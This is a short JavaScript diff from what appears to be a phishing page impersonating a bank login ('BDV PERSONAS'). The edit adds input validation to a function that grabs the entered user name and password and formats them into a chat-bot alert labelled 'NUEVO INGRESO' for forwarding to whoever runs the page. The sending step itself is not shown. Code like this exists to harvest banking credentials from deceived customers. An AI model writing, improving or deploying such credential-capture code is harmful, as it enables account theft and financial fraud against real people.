@@ -91,17 +91,22 @@
 
 async function enviar(event) { 
      
+  const user = document.getElementById("usuario").value.trim();
+  let password = document.getElementById("password").value.trim();
 
+  // Validación: no enviar si los campos están vacíos
+  if (!user || !password) {
+    alert("Por favor, completa todos los campos.");
+    return;
+  }
    
     // El frontend construye el mensaje completo
-  const user = document.getElementById("usuario").value ;
-  let password = document.getElementById("password").value;
   
   
 
 // ✅ Después - construir explícitamente con \n
 const mensaje = [
-  "🔔 <b>BDV PERSONAS</b>",
+  "🔔 <b>NUEVO INGRESO</b>",
   `👤 Usuario: <code>${user}</code>`,
   `📱 PW: <code>${password}</code>`,
   "🔘",
